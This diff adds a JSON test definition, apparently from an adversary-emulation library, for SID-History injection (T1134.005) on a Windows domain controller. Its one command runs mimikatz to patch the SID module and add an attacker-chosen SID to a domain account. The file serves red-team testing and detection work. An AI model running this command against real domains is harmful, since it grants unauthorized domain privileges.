@@ -1,0 +1,13 @@
+{
+  "ID": "T1134.005",
+  "Title": "Access Token Manipulation: SID-History Injection",
+  "Description": "This technique covers injecting an additional SID into a user account's SID-History attribute on a domain controller to grant elevated privileges and bypass access controls without legitimate group membership.",
+  "atomic_tests": [
+    {
+      "title": "Injection SID-History with mimikatz",
+      "auto_generated_guid": "6bef32e5-9456-4072-8f14-35566fb85401",
+      "description": "Uses mimikatz to patch the SID and inject an attacker-specified SID into the SID-History of a target domain account.",
+      "command": "#{mimikatz_path} \"privilege::debug\" \"sid::patch\" \"sid::add /sid:#{sid_to_inject} /sam:#{sam_account_name}\" \"exit\"\n"
+    }
+  ]
+}
